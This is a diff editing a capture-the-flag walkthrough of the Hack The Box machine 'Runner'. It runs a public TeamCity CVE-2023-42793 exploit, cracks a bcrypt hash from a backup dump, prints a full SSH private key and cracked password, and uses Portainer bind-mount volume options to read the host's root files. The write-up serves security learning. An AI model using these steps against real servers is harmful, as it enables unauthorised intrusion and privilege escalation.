@@ -6,13 +6,15 @@ thumbnail: https://labs.hackthebox.com/storage/avatars/029d258b4444bc4226b90b1f8
 active: false
 ---
 
+Runner is a Medium Linux box. A TeamCity server on a hidden subdomain is vulnerable to CVE-2023-42793, which mints an admin token; a backup dump then leaks user hashes and an SSH key for `john`. From there a Portainer instance, reachable with the same cracked password, is abused to bind-mount the host's filesystem into a container and read `root.txt`.
+
 # Enumeration
 
-Website itself doesn't have anything too interesting. Gobuster shows `/assets` is a path.
+The main site has little of interest; gobuster only finds an `/assets` path.
 
-Fuzzing for subdomains didn't return anything with my first couple of tries.
+Subdomain fuzzing came up empty on my first few wordlists.
 
-After not finding anything else I returned and tried some new lists and got a result:
+Coming back with a different list finally returned one:
 
 ```shell
 $ ffuf -w /usr/share/seclists/Discovery/DNS/bug-bounty-program-subdomains-trickest-inventory.txt -u http://runner.htb -H "HOST: FUZZ.runner.htb" -fs 154
@@ -21,21 +23,21 @@ teamcity
 
 # TeamCity
 
-TeamCity is a CI/CD Tool made by JetBrains. It's running version `2023.05.3 (build 129390)`. It's weak to `CVE-2023-42793`
+TeamCity is JetBrains' CI/CD server. This one is version `2023.05.3 (build 129390)`, which is vulnerable to `CVE-2023-42793`, an authentication bypass that lets you create an admin access token.
 
-Here's a POC we can use: [https://github.com/H454NSec/CVE-2023-42793](https://github.com/H454NSec/CVE-2023-42793)
+There's a public PoC: [https://github.com/H454NSec/CVE-2023-42793](https://github.com/H454NSec/CVE-2023-42793)
 
-We now have a login for the panel:
+It hands back working admin credentials for the panel:
 ```shell
 $ python3 rce.py -u http://teamcity.runner.htb/   
 [+] http://teamcity.runner.htb/login.html [<user>:<pass>]
 ```
 
-After doing some looking around, I made some attempts to create my own build config with a terminal command for a reverse shell. I wasn't able to get it to build though as it needed an "agent" which I don't believe I can add.
+I first tried adding a build step that ran a reverse shell, but a build needs an agent to run on and I couldn't attach one, so that was a dead end.
 
-While digging around I found a backup section under administration, once you create it there's a dump for the database.
+The admin area has a backup feature instead. Running one produces a dump that includes the database.
 
-We find these hashes under `users`.
+The `users` table holds the password hashes:
 
 ```csv
 ID, USERNAME, PASSWORD, NAME, EMAIL, LAST_LOGIN_TIMESTAMP, ALGORITHM
@@ -44,13 +46,13 @@ ID, USERNAME, PASSWORD, NAME, EMAIL, LAST_LOGIN_TIMESTAMP, ALGORITHM
 11, h454nsec6458, $2a$07$rCKkd6RTVc.MpnOU.Ipk4eAYyBHh/5NKES5CCwtuE4vrb.ZmE.OJC, , "", 1714992251695, BCRYPT
 ```
 
-Matthew is crackable:
+Matthew's hash cracks with rockyou:
 ```shell
 $ hashcat -m 3200 -a 0 '$2a$07$q.m8WQP8niXODv55lJVovOmxGtg6K/YPHbD48/JQsdGLulmeVo.Em' /usr/share/wordlists/rockyou.txt.gz
 matthew:piper123
 ```
 
-Looking through the backup some more we can find a private key: `/config/projects/AllProjects/pluginData/ssh_keys/ida_rsa`
+The backup also contains an SSH private key at `/config/projects/AllProjects/pluginData/ssh_keys/ida_rsa`:
 
 ```key
 -----BEGIN OPENSSH PRIVATE KEY-----
@@ -93,7 +95,7 @@ KgK8c9z2ecgZsAAAALam9obkBydW5uZXI=
 -----END OPENSSH PRIVATE KEY-----
 ```
 
-Set perms and generate the pub to find the username:
+Fix the permissions and derive the public key to see who it belongs to:
 ```shell
 $ chmod 600 john
 $ ssh-keygen -y -f john > john.pub
@@ -104,12 +106,12 @@ ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQCWTatGGbtPZ2DbPf5jqKhI5WzO82UDjBFLi3LyqsYx
 
 # User john
 
-SSH using the private key:
+The comment reads `john@runner`, so SSH in as john with the key:
 ```shell
 $ ssh john@runner.htb -i john.key
 ```
 
-Running linpeas we can find another subdomain:
+linpeas turns up another virtual host in `/etc/hosts`:
 ```shell
 ╔══════════╣ Hostname, hosts and DNS                                                                                                                           
 runner                                                                                                                                                         
@@ -117,38 +119,38 @@ runner
 127.0.1.1 runner runner.htb teamcity.runner.htb portainer-administration.runner.htb 
 ```
 
-It's running Portainer, a docker management tool.
+`portainer-administration.runner.htb` is running Portainer, a Docker management UI.
 
 # Portainer
 
-Simple enough, login with matthew's credentials cracked earlier: [http://portainer-administration.runner.htb/#!/auth](http://portainer-administration.runner.htb/#!/auth)
+Matthew's cracked password logs straight into it: [http://portainer-administration.runner.htb/#!/auth](http://portainer-administration.runner.htb/#!/auth)
 
 ```
 Username: matthew
 Password: piper123
 ```
 
-It's a pretty fresh install of portainer, not really much at first glance. It's running version `Community Edition 2.19.4`.
+It's a near-empty install running `Community Edition 2.19.4`.
 
-Two ideas come to mind.
+Two ways out of a container come to mind:
 
-* If you could create a privledged container you could escalate outside of it.
-* Mount the host's files to a container and look through shell.
+* Run a privileged container and break out to the host.
+* Bind-mount the host's filesystem into a container and read it directly.
 
 # Root
 
-Matthew doesn't have the permissions needed to create a priviledged container.
+Matthew can't create a privileged container, so the first idea is out.
 
-If we go to the volume tab we can add a custom driver, I spent a good hour just trying to understand how to use these options, it's not documented well at all and the error messages aren't detailed whatsoever.
+The volume tab does allow a custom driver with options, though. These aren't documented well and the errors are useless, so it took a while to land on the right combination.
 
-Add these options:
+These map the host's root into the volume:
 * `Name:` device `Value:` /
 * `Name:` type     `Value:` none
 * `Name:` o          `Value:` bind
 
-Now simply create a container using the ubuntu image already installed: `sha256:ca2b0f26964cf2e80ba3e084d5983dab293fdb87485dc6445f3f7bbfc89d7459`
+Create a container from the Ubuntu image that's already present (`sha256:ca2b0f26964cf2e80ba3e084d5983dab293fdb87485dc6445f3f7bbfc89d7459`).
 
-Add `/mnt/host` as the created volume, and then open the shell you can get `root.txt`.
+Mount the new volume at `/mnt/host`, open a console into the container, and `root.txt` is readable:
 
 ```shell
 $ cat /mnt/host/root/root.txt
